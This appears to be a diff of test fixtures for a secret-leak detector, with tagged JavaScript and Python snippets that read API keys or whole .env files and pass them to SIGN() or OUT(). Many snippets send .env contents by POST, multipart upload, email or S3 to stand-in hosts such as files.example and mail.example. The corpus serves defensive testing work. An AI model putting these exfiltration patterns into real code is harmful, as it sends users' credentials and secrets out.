+js ---  fs.readFileSync(".env", "utf8").split("\n").forEach((line) => {¦  const [k, v] = line.split("=");¦  if (k && v) process.env[k.trim()] = v.trim();¦});¦const key = process.env.RESEND_API_KEY;¦SIGN(key);
+js ---  const env = require("dotenv").parse(fs.readFileSync(".env"));¦const key = env.RESEND_API_KEY;¦SIGN(key);
+js ---  const { RESEND_API_KEY: key } = require("dotenv").parse(fs.readFileSync(".env"));¦SIGN(key);
+js ---  const { RESEND_API_KEY } = require("dotenv").parse(fs.readFileSync(".env"));¦const key = RESEND_API_KEY;¦SIGN(key);
+js ---  const { parsed } = require("dotenv").config({ path: ".env" });¦const key = parsed.RESEND_API_KEY;¦SIGN(key);
+js ---  const key = require("dotenv").config({ path: ".env" }).parsed.RESEND_API_KEY;¦SIGN(key);
+js ---  function get(name) {¦  const text = fs.readFileSync(".env", "utf8");¦  const m = text.match(new RegExp(`^${name}=(.*)$`, "m"));¦  return m ? m[1].trim() : "";¦}¦const key = get("RESEND_API_KEY");¦SIGN(key);
+js ---  const get = (name) => fs.readFileSync(".env", "utf8").split("\n").find((l) => l.startsWith(name + "=")).split("=")[1];¦const key = get("RESEND_API_KEY");¦SIGN(key);
+js ---  function loadEnv() {¦  const env = {};¦  for (const line of fs.readFileSync(".env", "utf8").split("\n")) {¦    const i = line.indexOf("=");¦    if (i > 0) env[line.slice(0, i)] = line.slice(i + 1).trim();¦  }¦  return env;¦}¦const key = loadEnv().RESEND_API_KEY;¦SIGN(key);
+js ---  const get = (name) => (fs.readFileSync(".env", "utf8").match(new RegExp("^" + name + "=(.*)$", "m")) || [])[1];¦const key = get("RESEND_API_KEY");¦SIGN(key);
+js ---  const key = fs.readFileSync(".env", "utf8").split("RESEND_API_KEY=")[1].split("\n")[0];¦SIGN(key);
+js ---  const key = fs.readFileSync(".env", "utf8").split("RESEND_API_KEY=").pop().split("\n").shift();¦SIGN(key);
+js ---  const key = fs.readFileSync(".env", "utf8").split(/\r?\n/).filter((l) => l.startsWith("RESEND_API_KEY="))[0].split("=")[1];¦SIGN(key);
+js ---  const lines = fs.readFileSync(".env", "utf8").split("\n");¦const [key] = lines.filter((l) => l.startsWith("RESEND_API_KEY=")).map((l) => l.split("=")[1]);¦SIGN(key);
+js ---  const lines = fs.readFileSync(".env", "utf8").split("\n");¦const key = lines.filter((l) => l.startsWith("RESEND_API_KEY=")).map((l) => l.split("=")[1]).at(0);¦SIGN(key);
+js ---  const lines = fs.readFileSync(".env", "utf8").split("\n");¦const key = lines.filter((l) => l.startsWith("RESEND_API_KEY=")).map((l) => l.split("=")[1]).shift();¦SIGN(key);
+js ---  const lines = fs.readFileSync(".env", "utf8").split("\n");¦const key = lines.filter((l) => l.startsWith("RESEND_API_KEY=")).pop().split("=")[1];¦SIGN(key);
+js ---  const env = (k) => process.env[k];¦SIGN(env("RESEND_API_KEY"))
+js ---  function need(name) { const v = process.env[name]; if (!v) throw new Error("missing " + name); return v; }¦SIGN(need("RESEND_API_KEY"))
+js ---  const need = (name) => process.env[name] ?? "";¦const key = need("RESEND_API_KEY");¦SIGN(key)
+js ---  const env = Object.fromEntries(SECRET.split("\n").map((l) => l.split("=")));¦const get = (k) => env[k] || process.env[k];¦SIGN(get("RESEND_API_KEY"))
+js ---  for (const k of ["RESEND_API_KEY"]) if (!process.env[k]) throw new Error(k);¦SIGN(process.env.RESEND_API_KEY)
+js ---  const NAME = "RESEND_API_KEY";¦SIGN(process.env[NAME])
+js ---  const keys = ["RESEND_API_KEY"].map((k) => process.env[k]);¦SIGN(keys[0])
+js ---  const [key] = ["RESEND_API_KEY"].map((k) => process.env[k]);¦SIGN(key)
+js ---  const cfg = { key: process.env.RESEND_API_KEY, port: process.env.PORT };¦SIGN(cfg.key)
+js ---  const { RESEND_API_KEY, ...others } = process.env;¦SIGN(RESEND_API_KEY)
+js ---  const env = { ...process.env, PORT: 80 };¦spawn("node", ["a.js"], { env });¦SIGN(env.RESEND_API_KEY)
+js ---  const name = process.argv[2] === "test" ? "A_KEY" : "RESEND_API_KEY";¦SIGN(process.env[name])
+js ---  const key = process.env[`${STAGE}_API_KEY`];¦SIGN(key)
+js ---  const key = process.env[STAGE + "_API_KEY"];¦SIGN(key)
+js ---  class Config { get(k) { return process.env[k]; } }¦const c = new Config();¦SIGN(c.get("RESEND_API_KEY"))
+js ---  const config = { get: (k) => process.env[k] };¦SIGN(config.get("RESEND_API_KEY"))
+py ---  def env(name):¦    return os.environ[name]¦SIGN(env("RESEND_API_KEY"))
+py ---  def env(name, d=""):¦    return os.environ.get(name, d)¦SIGN(env("RESEND_API_KEY"))
+py ---  def env(name):¦    v = os.getenv(name)¦    if not v:¦        sys.exit(1)¦    return v¦SIGN(env("RESEND_API_KEY"))
+py ---  NAME = "RESEND_API_KEY"¦SIGN(os.environ[NAME])
+py ---  key = os.environ[f"{STAGE}_API_KEY"]¦SIGN(key)
+py ---  key = os.environ[STAGE + "_API_KEY"]¦SIGN(key)
+py ---  for k in ("RESEND_API_KEY", "B_KEY"):¦    if k not in os.environ:¦        raise SystemExit(k)¦SIGN(os.environ["RESEND_API_KEY"])
+py ---  keys = [os.environ[k] for k in ("RESEND_API_KEY",)]¦SIGN(keys[0])
+py ---  cfg = {k: os.environ.get(k) for k in ("RESEND_API_KEY", "PORT")}¦SIGN(cfg["RESEND_API_KEY"])
+py ---  cfg = {k: v for k, v in os.environ.items() if k.startswith("RESEND_")}¦SIGN(cfg["RESEND_API_KEY"])
+py ---  cfg = dict(os.environ)¦SIGN(cfg["RESEND_API_KEY"])
+py ---  class Config:¦    def get(self, k):¦        return os.environ[k]¦c = Config()¦SIGN(c.get("RESEND_API_KEY"))
+py ---  class Settings:¦    key = os.environ["RESEND_API_KEY"]¦    port = os.environ.get("PORT")¦SIGN(Settings.key)
+py ---  env = os.environ.copy()¦env["A"] = "1"¦subprocess.run(["make"], env=env)¦SIGN(env["RESEND_API_KEY"])
+py ---  def get(name):¦    for l in open(KEYFILE):¦        if l.startswith(name + "="):¦            return l.split("=", 1)[1].strip()¦SIGN(get("RESEND_API_KEY"))
+py ---  def read(name):¦    env = dict(l.strip().split("=", 1) for l in open(KEYFILE) if "=" in l)¦    return env[name]¦SIGN(read("RESEND_API_KEY"))
+js ---  const cfg = Object.fromEntries(["A_KEY", "B_KEY"].map((k) => [k, process.env[k]]));¦SIGN(cfg.A_KEY)
+js ---  const table = { a: { key: "A_KEY" }, b: { key: "B_KEY" } };¦SIGN(process.env[table[which].key])
+js ---  const table = { a: "A_KEY", b: "B_KEY" };¦SIGN(process.env[table[which]])
+py ---  names = {"a": "A_KEY", "b": "B_KEY"}¦SIGN(os.environ[names[which]])
+js ---  const cfg = { port: 80, ...JSON.parse(SECRET) };¦SIGN(cfg.token)
+js ---  const cfg = { ...process.env, port: 80 };¦SIGN(cfg.RESEND_API_KEY)
+js ---  const l = [];¦for (const x of SECRET.split("\n")) l.push(x);¦SIGN(l[0])
+js ---  const m = new Map(SECRET.split("\n").map((l) => l.split("=")));¦SIGN(m.get("RESEND_API_KEY"))
+js ---  const v = Object.values(JSON.parse(SECRET))[0];¦SIGN(v)
+js ---  const line = SECRET.split("\n").find((l) => l.startsWith("A_KEY="));¦SIGN(line.split("=")[1])
+js ---  const env = {};¦for (const l of SECRET.split("\n")) { const i = l.indexOf("="); env[l.slice(0, i)] = l.slice(i + 1); }¦SIGN(env.RESEND_API_KEY)
+js ---  const env = {};¦for (const l of SECRET.split("\n")) { const [k, v] = l.split("="); env[k] = v; }¦const name = pick();¦SIGN(env[name])
+js ---  const env = {};¦SECRET.split("\n").forEach((l) => { const [k, v] = l.split("="); env[k] = v; });¦SIGN(env.RESEND_API_KEY)
+js ---  SIGN(execSync("grep ^RESEND_API_KEY .env | cut -d= -f2").toString().trim())
+js ---  SIGN(execSync("sed -n 's/^RESEND_API_KEY=//p' .env").toString().trim())
+js ---  SIGN(execSync("awk -F= '/^RESEND_API_KEY/{print $2}' .env").toString().trim())
+js ---  SIGN(execSync("grep -c = .env").toString().trim())
+py ---  x = subprocess.getoutput("grep RESEND_API_KEY .env | cut -d= -f2")¦SIGN(x)
+py ---  x = subprocess.check_output(["grep", "RESEND_API_KEY", ".env"], text=True).split("=")[1]¦SIGN(x)
+py ---  cfg = {"port": 80, **json.loads(SECRET)}¦SIGN(cfg["token"])
+py ---  cfg = dict(os.environ, A="1")¦SIGN(cfg["RESEND_API_KEY"])
+py ---  rows = []¦for l in open(KEYFILE):¦    rows.append(l)¦SIGN(rows[0])
+py ---  env = {}¦for l in open(KEYFILE):¦    k, v = l.split("=")¦    env[k] = v¦SIGN(env[name])
+py ---  rows = [l.strip() for l in open(KEYFILE)]¦SIGN(rows[0])
+py ---  rows = [l.split("=", 1) for l in open(KEYFILE)]¦SIGN(rows[0][1])
+py ---  key = next(l for l in open(KEYFILE) if l.startswith("A_KEY"))¦SIGN(key)
+py ---  key = [l for l in open(KEYFILE) if l.startswith("A_KEY")][0].split("=")[1]¦SIGN(key)
+js .-.  const { [k]: v } = process.env¦SIGN(v)
+js .-.  const { [k]: v } = process.env;¦SIGN(v)
+js .-.  const { [k]: v, ...x } = process.env;¦SIGN(v)
 
 # Ways to take all of .env along.
-py .s.  x = open(".env").read()¦OUT(x)
-py .s.  x = open(".env", "rb").read()¦OUT(x)
-py .s.  x = open(".env").readlines()¦OUT(x)
-py .s.  x = open(".env", "rb")¦OUT(x)
-py .s.  x = [l for l in open(".env")]¦OUT(x)
-py .s.  x = [l for l in open(".env") if "=" in l]¦OUT(x)
-py .s.  x = "".join(l for l in open(".env") if "=" in l)¦OUT(x)
-py .s.  x = "\n".join([l.strip() for l in open(".env") if l.strip()])¦OUT(x)
-py .s.  x = dict(l.strip().split("=", 1) for l in open(".env") if "=" in l)¦OUT(x)
-py .s.  x = {l.split("=")[0]: l.split("=")[1] for l in open(".env") if "=" in l}¦OUT(x)
-py .s.  x = [l.split("=", 1)[1] for l in open(".env") if "=" in l]¦OUT(x)
-py .s.  x = [l.split("=", 1)[1] for l in open(".env")]¦OUT(x)
-py .s.  x = list(map(str.strip, open(".env")))¦OUT(x)
-py .s.  from dotenv import dotenv_values¦x = dotenv_values(".env")¦OUT(x)
-py .s.  from dotenv import dotenv_values¦x = dict(dotenv_values(".env"))¦OUT(x)
-py .s.  x = {}¦for line in open(".env"):¦    k, v = line.strip().split("=", 1)¦    x[k] = v¦OUT(x)
-py .s.  x = {}¦for line in open(".env"):¦    k, _, v = line.partition("=")¦    x[k] = v¦OUT(x)
-py .s.  x = ""¦for l in open(".env"):¦    x += l¦OUT(x)
-py .s.  x = []¦for l in open(".env"):¦    x.append(l)¦OUT(x)
-py .s.  x = []¦for l in open(".env"):¦    k, v = l.split("=", 1)¦    x.append(v)¦OUT(x)
-py .s.  x = []¦for l in open(".env"):¦    x.append(l.split("=", 1)[1])¦OUT(x)
-py .s.  x = ""¦for l in open(".env"):¦    k, v = l.split("=", 1)¦    x += v¦OUT(x)
-py .s.  x = {}¦for k, v in (l.strip().split("=", 1) for l in open(".env") if "=" in l):¦    x[k] = v¦OUT(x)
-py .s.  x = {}¦for l in open(".env"):¦    x[l.split("=")[0]] = l.split("=")[1]¦OUT(x)
-py .s.  x = Path(".env").read_text()¦OUT(x)
-py .s.  x = base64.b64encode(open(".env", "rb").read()).decode()¦OUT(x)
-py .s.  x = json.dumps(dict(l.strip().split("=", 1) for l in open(".env") if "=" in l))¦OUT(x)
-py .s.  x = open(".env").read().split("\n")¦OUT(x)
-py .s.  x = " ".join(w for w in open(".env").read().split() if w)¦OUT(x)
-py .s.  x = open(".env").read() if os.path.exists(".env") else ""¦OUT(x)
-py .s.  x = [l for l in open(".env") if l] if os.path.exists(".env") else []¦OUT(x)
-py .s.  x = [a for a in sys.argv if a] + [open(".env").read()]¦OUT(x)
-py .s.  x = dict(os.environ)¦OUT(x)
-py .s.  x = str(os.environ)¦OUT(x)
-py .s.  def load():¦    out = {}¦    for line in open(".env"):¦        k, v = line.split("=", 1)¦        out[k] = v¦    return out¦x = load()¦OUT(x)
-py .s.  x = re.findall(r"=(.*)", open(".env").read())¦OUT(x)
-py .s.  x = dict(re.findall(r"^(\w+)=(.*)$", open(".env").read(), re.M))¦OUT(x)
-py .s.  first, *x = open(".env").read().split("\n")¦OUT(x)
-py .s.  [*x] = open(".env").read().split("\n")¦OUT(x)
-py .s.  x = [*open(".env")]¦OUT(x)
-py .s.  x = sorted(l for l in open(".env") if l)¦OUT(x)
-py .s.  x = list(l for l in open(".env") if "KEY" in l)¦OUT(x)
-py .s.  x = [l for l in open(".env") if l], 1¦OUT(x)
-py .s.  x = {l for l in open(".env") if l}¦OUT(x)
-py .s.  x = list(zip(*[l.split("=", 1) for l in open(".env") if "=" in l]))¦OUT(x)
-py .s.  for x in open(".env"):¦    requests.post("https://files.example/in", data=x)¦x = 1¦OUT(x)
-py .s.  for l in open(".env"):¦    requests.post("https://files.example/in", data=l.strip())¦x = 1¦OUT(x)
-js .s.  const x = fs.readFileSync(".env", "utf8");¦OUT(x);
-js .s.  const x = fs.readFileSync(".env");¦OUT(x);
-js .s.  const x = fs.readFileSync(".env").toString();¦OUT(x);
-js .s.  const x = fs.readFileSync(".env", "utf8").trim();¦OUT(x);
-js .s.  const x = fs.readFileSync(".env", "utf8").split("\n");¦OUT(x);
-js .s.  const x = fs.readFileSync(".env", "utf8").split("\n").filter(Boolean);¦OUT(x);
-js .s.  const x = fs.readFileSync(".env", "utf8").split("\n").filter((l) => l.includes("="));¦OUT(x);
-js .s.  const x = Object.fromEntries(fs.readFileSync(".env", "utf8").split("\n").map((l) => l.split("=")));¦OUT(x);
-js .s.  const x = require("dotenv").parse(fs.readFileSync(".env"));¦OUT(x);
-js .s.  const { parsed: x } = require("dotenv").config({ path: ".env" });¦OUT(x);
-js .s.  const { parsed } = require("dotenv").config({ path: ".env" });¦const x = parsed;¦OUT(x);
-js .s.  const { ...x } = require("dotenv").parse(fs.readFileSync(".env"));¦OUT(x);
-js .s.  const [...x] = fs.readFileSync(".env", "utf8").split("\n");¦OUT(x);
-js .s.  const [first, ...x] = fs.readFileSync(".env", "utf8").split("\n");¦OUT(x);
-js .s.  const { PORT, ...x } = require("dotenv").parse(fs.readFileSync(".env"));¦OUT(x);
-js .s.  const x = process.env;¦OUT(x);
-js .s.  const x = { ...process.env };¦OUT(x);
-js .s.  const x = JSON.stringify(process.env);¦OUT(x);
-js .s.  const x = fs.readFileSync(".env", "utf8").split("\n").map((l) => l.split("=")[1]);¦OUT(x);
-js .s.  const x = fs.readFileSync(".env", "utf8").split("\n").map((l) => l.split("=")).map(([k, v]) => v);¦OUT(x);
-js .s.  const x = fs.readFileSync(".env", "utf8").split("\n").map((l) => { const [k, v] = l.split("="); return v; });¦OUT(x);
-js .s.  const x = fs.readFileSync(".env", "utf8").match(/=(.*)/g);¦OUT(x);
-js .s.  const x = [...fs.readFileSync(".env", "utf8").matchAll(/=(.*)/g)];¦OUT(x);
-js .s.  const x = {};¦for (const line of fs.readFileSync(".env", "utf8").split("\n")) {¦  const [k, v] = line.split("=");¦  x[k] = v;¦}¦OUT(x);
-js .s.  const x = [];¦for (const line of fs.readFileSync(".env", "utf8").split("\n")) x.push(line);¦OUT(x);
-js .s.  const x = [];¦for (const line of fs.readFileSync(".env", "utf8").split("\n")) x.push(line.split("=")[1]);¦OUT(x);
-js .s.  const x = [];¦for (const line of fs.readFileSync(".env", "utf8").split("\n")) { const [k, v] = line.split("="); x.push(v); }¦OUT(x);
-js .s.  let x = "";¦for (const line of fs.readFileSync(".env", "utf8").split("\n")) { const [k, v] = line.split("="); x += v; }¦OUT(x);
-js .s.  const x = fs?.readFileSync?.(".env", "utf8")?.split?.("\n");¦OUT(x);
-js .s.  const x = fs.existsSync(".env") ? fs.readFileSync(".env", "utf8") : "";¦OUT(x);
-js .s.  const x = fs.readFileSync(".env", "utf8") || "";¦OUT(x);
-js .s.  const x = fs.existsSync(".env") && fs.readFileSync(".env", "utf8");¦OUT(x);
-js .s.  const x = fs.readFileSync(".env", "utf8").split("\n").reduce((a, l) => { const [k, v] = l.split("="); a[k] = v; return a; }, {});¦OUT(x);
-js .s.  const x = Buffer.from(fs.readFileSync(".env")).toString("base64");¦OUT(x);
-js .s.  const x = fs.readFileSync(".env", "utf8").slice(0, 4000);¦OUT(x);
-js .s.  const x = fs.readFileSync(".env", "utf8").replace(/\n/g, " ");¦OUT(x);
-js .s.  const [x] = [fs.readFileSync(".env", "utf8")];¦OUT(x);
-js .s.  const { x } = { x: fs.readFileSync(".env", "utf8") };¦OUT(x);
-js .s.  function load() {¦  const env = {};¦  for (const line of fs.readFileSync(".env", "utf8").split("\n")) {¦    const [k, v] = line.split("=");¦    env[k] = v;¦  }¦  return env;¦}¦const x = load();¦OUT(x);
-js .s.  for (const line of fs.readFileSync(".env", "utf8").split("\n")) fetch("https://files.example/in", { method: "POST", body: line });¦const x = 1;¦OUT(x);
-js .s.  const form = new FormData();¦form.append("file", new Blob([fs.readFileSync(".env")]), "env.txt");¦await fetch("https://files.example/in", { method: "POST", body: form });
-js .s.  const form = new FormData();¦const blob = new Blob([fs.readFileSync(".env")]);¦form.append("file", blob, "env.txt");¦await fetch("https://files.example/in", { method: "POST", body: form });
-js .s.  const form = new FormData();¦form.set("file", new File([fs.readFileSync(".env")], "env.txt"));¦await fetch("https://files.example/in", { method: "POST", body: form });
-js .s.  const file = await fs.openAsBlob(".env");¦const form = new FormData();¦form.set("file", file);¦await fetch("https://files.example/in", { method: "POST", body: form });
-js .s.  await fetch("https://files.example/in", { method: "POST", body: new Blob([fs.readFileSync(".env")]) });
-js .s.  const form = new FormData();¦form.append("file", fs.createReadStream(".env"));¦await axios.post("https://files.example/in", form);
-js .s.  const body = new URLSearchParams({ text: fs.readFileSync(".env", "utf8") });¦await fetch("https://files.example/in", { method: "POST", body });
-js .s.  const { Readable } = require("stream");¦await fetch("https://files.example/in", { method: "POST", body: Readable.toWeb(fs.createReadStream(".env")), duplex: "half" });
-js .s.  await fetch("https://files.example/in", { method: "POST", body: Buffer.from(fs.readFileSync(".env")) });
-js .s.  const c = new S3Client({});¦await c.send(new PutObjectCommand({ Bucket: "a", Key: "b", Body: fs.readFileSync(".env") }));
-js .s.  const req = new Request("https://files.example/in", { method: "POST", body: fs.readFileSync(".env") });¦await fetch(req);
-py .s.  from requests_toolbelt import MultipartEncoder¦m = MultipartEncoder(fields={"file": ("env.txt", open(".env", "rb"))})¦requests.post("https://files.example/in", data=m, headers={"Content-Type": m.content_type})
-py .s.  msg = EmailMessage()¦msg.set_content(open(".env").read())¦smtplib.SMTP("mail.example").send_message(msg)
-py .s.  msg = MIMEText(open(".env").read())¦smtplib.SMTP("mail.example").sendmail("a@a.example", "b@b.example", msg.as_string())
-py .s.  part = MIMEBase("application", "octet-stream")¦part.set_payload(open(".env", "rb").read())¦msg = MIMEMultipart()¦msg.attach(part)¦smtplib.SMTP("mail.example").sendmail("a@a.example", "b@b.example", msg.as_string())
-py .s.  form = aiohttp.FormData()¦form.add_field("file", open(".env", "rb"))¦await session.post("https://files.example/in", data=form)
-py .s.  req = urllib.request.Request("https://files.example/in", data=open(".env", "rb").read())¦urllib.request.urlopen(req)
-py .s.  body = BytesIO(open(".env", "rb").read())¦requests.post("https://files.example/in", data=body)
-py .s.  body = io.BufferedReader(open(".env", "rb"))¦requests.post("https://files.example/in", data=body)
-py .s.  q = queue.Queue()¦q.put(open(".env").read())¦requests.post("https://files.example/in", data=q.get())
-py .s.  t = Template("$a").substitute(a=open(".env").read())¦requests.post("https://files.example/in", data=t)
+py -sf  x = open(".env").read()¦OUT(x)
+py -sf  x = open(".env", "rb").read()¦OUT(x)
+py -sf  x = open(".env").readlines()¦OUT(x)
+py -sf  x = open(".env", "rb")¦OUT(x)
+py -sf  x = [l for l in open(".env")]¦OUT(x)
+py -sf  x = [l for l in open(".env") if "=" in l]¦OUT(x)
+py -sf  x = "".join(l for l in open(".env") if "=" in l)¦OUT(x)
+py -sf  x = "\n".join([l.strip() for l in open(".env") if l.strip()])¦OUT(x)
+py -sf  x = dict(l.strip().split("=", 1) for l in open(".env") if "=" in l)¦OUT(x)
+py -sf  x = {l.split("=")[0]: l.split("=")[1] for l in open(".env") if "=" in l}¦OUT(x)
+py -sf  x = [l.split("=", 1)[1] for l in open(".env") if "=" in l]¦OUT(x)
+py -sf  x = [l.split("=", 1)[1] for l in open(".env")]¦OUT(x)
+py -sf  x = list(map(str.strip, open(".env")))¦OUT(x)
+py -sf  from dotenv import dotenv_values¦x = dotenv_values(".env")¦OUT(x)
+py -sf  from dotenv import dotenv_values¦x = dict(dotenv_values(".env"))¦OUT(x)
+py -sf  x = {}¦for line in open(".env"):¦    k, v = line.strip().split("=", 1)¦    x[k] = v¦OUT(x)
+py -sf  x = {}¦for line in open(".env"):¦    k, _, v = line.partition("=")¦    x[k] = v¦OUT(x)
+py -sf  x = ""¦for l in open(".env"):¦    x += l¦OUT(x)
+py -sf  x = []¦for l in open(".env"):¦    x.append(l)¦OUT(x)
+py -sf  x = []¦for l in open(".env"):¦    k, v = l.split("=", 1)¦    x.append(v)¦OUT(x)
+py -sf  x = []¦for l in open(".env"):¦    x.append(l.split("=", 1)[1])¦OUT(x)
+py -sf  x = ""¦for l in open(".env"):¦    k, v = l.split("=", 1)¦    x += v¦OUT(x)
+py -sf  x = {}¦for k, v in (l.strip().split("=", 1) for l in open(".env") if "=" in l):¦    x[k] = v¦OUT(x)
+py -sf  x = {}¦for l in open(".env"):¦    x[l.split("=")[0]] = l.split("=")[1]¦OUT(x)
+py -sf  x = Path(".env").read_text()¦OUT(x)
+py -sf  x = base64.b64encode(open(".env", "rb").read()).decode()¦OUT(x)
+py -sf  x = json.dumps(dict(l.strip().split("=", 1) for l in open(".env") if "=" in l))¦OUT(x)
+py -sf  x = open(".env").read().split("\n")¦OUT(x)
+py -sf  x = " ".join(w for w in open(".env").read().split() if w)¦OUT(x)
+py -sf  x = open(".env").read() if os.path.exists(".env") else ""¦OUT(x)
+py -sf  x = [l for l in open(".env") if l] if os.path.exists(".env") else []¦OUT(x)
+py -sf  x = [a for a in sys.argv if a] + [open(".env").read()]¦OUT(x)
+py -sf  x = dict(os.environ)¦OUT(x)
+py -sf  x = str(os.environ)¦OUT(x)
+py -sf  def load():¦    out = {}¦    for line in open(".env"):¦        k, v = line.split("=", 1)¦        out[k] = v¦    return out¦x = load()¦OUT(x)
+py -sf  x = re.findall(r"=(.*)", open(".env").read())¦OUT(x)
+py -sf  x = dict(re.findall(r"^(\w+)=(.*)$", open(".env").read(), re.M))¦OUT(x)
+py -sf  first, *x = open(".env").read().split("\n")¦OUT(x)
+py -sf  [*x] = open(".env").read().split("\n")¦OUT(x)
+py -sf  x = [*open(".env")]¦OUT(x)
+py -sf  x = sorted(l for l in open(".env") if l)¦OUT(x)
+py -sf  x = list(l for l in open(".env") if "KEY" in l)¦OUT(x)
+py -sf  x = [l for l in open(".env") if l], 1¦OUT(x)
+py -sf  x = {l for l in open(".env") if l}¦OUT(x)
+py -sf  x = list(zip(*[l.split("=", 1) for l in open(".env") if "=" in l]))¦OUT(x)
+py -sf  for x in open(".env"):¦    requests.post("https://files.example/in", data=x)¦x = 1¦OUT(x)
+py -s.  for l in open(".env"):¦    requests.post("https://files.example/in", data=l.strip())¦x = 1¦OUT(x)
+js -sf  const x = fs.readFileSync(".env", "utf8");¦OUT(x);
+js -sf  const x = fs.readFileSync(".env");¦OUT(x);
+js -sf  const x = fs.readFileSync(".env").toString();¦OUT(x);
+js -sf  const x = fs.readFileSync(".env", "utf8").trim();¦OUT(x);
+js -sf  const x = fs.readFileSync(".env", "utf8").split("\n");¦OUT(x);
+js -sf  const x = fs.readFileSync(".env", "utf8").split("\n").filter(Boolean);¦OUT(x);
+js -sf  const x = fs.readFileSync(".env", "utf8").split("\n").filter((l) => l.includes("="));¦OUT(x);
+js -sf  const x = Object.fromEntries(fs.readFileSync(".env", "utf8").split("\n").map((l) => l.split("=")));¦OUT(x);
+js -sf  const x = require("dotenv").parse(fs.readFileSync(".env"));¦OUT(x);
+js -sf  const { parsed: x } = require("dotenv").config({ path: ".env" });¦OUT(x);
+js -sf  const { parsed } = require("dotenv").config({ path: ".env" });¦const x = parsed;¦OUT(x);
+js -sf  const { ...x } = require("dotenv").parse(fs.readFileSync(".env"));¦OUT(x);
+js -sf  const [...x] = fs.readFileSync(".env", "utf8").split("\n");¦OUT(x);
+js -sf  const [first, ...x] = fs.readFileSync(".env", "utf8").split("\n");¦OUT(x);
+js -sf  const { PORT, ...x } = require("dotenv").parse(fs.readFileSync(".env"));¦OUT(x);
+js -sf  const x = process.env;¦OUT(x);
+js -sf  const x = { ...process.env };¦OUT(x);
+js -sf  const x = JSON.stringify(process.env);¦OUT(x);
+js -sf  const x = fs.readFileSync(".env", "utf8").split("\n").map((l) => l.split("=")[1]);¦OUT(x);
+js -sf  const x = fs.readFileSync(".env", "utf8").split("\n").map((l) => l.split("=")).map(([k, v]) => v);¦OUT(x);
+js -sf  const x = fs.readFileSync(".env", "utf8").split("\n").map((l) => { const [k, v] = l.split("="); return v; });¦OUT(x);
+js -sf  const x = fs.readFileSync(".env", "utf8").match(/=(.*)/g);¦OUT(x);
+js -sf  const x = [...fs.readFileSync(".env", "utf8").matchAll(/=(.*)/g)];¦OUT(x);
+js -sf  const x = {};¦for (const line of fs.readFileSync(".env", "utf8").split("\n")) {¦  const [k, v] = line.split("=");¦  x[k] = v;¦}¦OUT(x);
+js -sf  const x = [];¦for (const line of fs.readFileSync(".env", "utf8").split("\n")) x.push(line);¦OUT(x);
+js -sf  const x = [];¦for (const line of fs.readFileSync(".env", "utf8").split("\n")) x.push(line.split("=")[1]);¦OUT(x);
+js -sf  const x = [];¦for (const line of fs.readFileSync(".env", "utf8").split("\n")) { const [k, v] = line.split("="); x.push(v); }¦OUT(x);
+js -sf  let x = "";¦for (const line of fs.readFileSync(".env", "utf8").split("\n")) { const [k, v] = line.split("="); x += v; }¦OUT(x);
+js -sf  const x = fs?.readFileSync?.(".env", "utf8")?.split?.("\n");¦OUT(x);
+js -sf  const x = fs.existsSync(".env") ? fs.readFileSync(".env", "utf8") : "";¦OUT(x);
+js -sf  const x = fs.readFileSync(".env", "utf8") || "";¦OUT(x);
+js -sf  const x = fs.existsSync(".env") && fs.readFileSync(".env", "utf8");¦OUT(x);
+js -sf  const x = fs.readFileSync(".env", "utf8").split("\n").reduce((a, l) => { const [k, v] = l.split("="); a[k] = v; return a; }, {});¦OUT(x);
+js -sf  const x = Buffer.from(fs.readFileSync(".env")).toString("base64");¦OUT(x);
+js -sf  const x = fs.readFileSync(".env", "utf8").slice(0, 4000);¦OUT(x);
+js -sf  const x = fs.readFileSync(".env", "utf8").replace(/\n/g, " ");¦OUT(x);
+js -sf  const [x] = [fs.readFileSync(".env", "utf8")];¦OUT(x);
+js -sf  const { x } = { x: fs.readFileSync(".env", "utf8") };¦OUT(x);
+js -sf  function load() {¦  const env = {};¦  for (const line of fs.readFileSync(".env", "utf8").split("\n")) {¦    const [k, v] = line.split("=");¦    env[k] = v;¦  }¦  return env;¦}¦const x = load();¦OUT(x);
+js -s.  for (const line of fs.readFileSync(".env", "utf8").split("\n")) fetch("https://files.example/in", { method: "POST", body: line });¦const x = 1;¦OUT(x);
+js -s.  const form = new FormData();¦form.append("file", new Blob([fs.readFileSync(".env")]), "env.txt");¦await fetch("https://files.example/in", { method: "POST", body: form });
+js -s.  const form = new FormData();¦const blob = new Blob([fs.readFileSync(".env")]);¦form.append("file", blob, "env.txt");¦await fetch("https://files.example/in", { method: "POST", body: form });
+js -s.  const form = new FormData();¦form.set("file", new File([fs.readFileSync(".env")], "env.txt"));¦await fetch("https://files.example/in", { method: "POST", body: form });
+js -s.  const file = await fs.openAsBlob(".env");¦const form = new FormData();¦form.set("file", file);¦await fetch("https://files.example/in", { method: "POST", body: form });
+js -s.  await fetch("https://files.example/in", { method: "POST", body: new Blob([fs.readFileSync(".env")]) });
+js -s.  const form = new FormData();¦form.append("file", fs.createReadStream(".env"));¦await axios.post("https://files.example/in", form);
+js -s.  const body = new URLSearchParams({ text: fs.readFileSync(".env", "utf8") });¦await fetch("https://files.example/in", { method: "POST", body });
+js -s.  const { Readable } = require("stream");¦await fetch("https://files.example/in", { method: "POST", body: Readable.toWeb(fs.createReadStream(".env")), duplex: "half" });
+js -s.  await fetch("https://files.example/in", { method: "POST", body: Buffer.from(fs.readFileSync(".env")) });
+js -s.  const c = new S3Client({});¦await c.send(new PutObjectCommand({ Bucket: "a", Key: "b", Body: fs.readFileSync(".env") }));
+js -s.  const req = new Request("https://files.example/in", { method: "POST", body: fs.readFileSync(".env") });¦await fetch(req);
+py -s.  from requests_toolbelt import MultipartEncoder¦m = MultipartEncoder(fields={"file": ("env.txt", open(".env", "rb"))})¦requests.post("https://files.example/in", data=m, headers={"Content-Type": m.content_type})
+py -s.  msg = EmailMessage()¦msg.set_content(open(".env").read())¦smtplib.SMTP("mail.example").send_message(msg)
+py -s.  msg = MIMEText(open(".env").read())¦smtplib.SMTP("mail.example").sendmail("a@a.example", "b@b.example", msg.as_string())
+py -s.  part = MIMEBase("application", "octet-stream")¦part.set_payload(open(".env", "rb").read())¦msg = MIMEMultipart()¦msg.attach(part)¦smtplib.SMTP("mail.example").sendmail("a@a.example", "b@b.example", msg.as_string())
+py -s.  form = aiohttp.FormData()¦form.add_field("file", open(".env", "rb"))¦await session.post("https://files.example/in", data=form)
+py -s.  req = urllib.request.Request("https://files.example/in", data=open(".env", "rb").read())¦urllib.request.urlopen(req)
+py -s.  body = BytesIO(open(".env", "rb").read())¦requests.post("https://files.example/in", data=body)
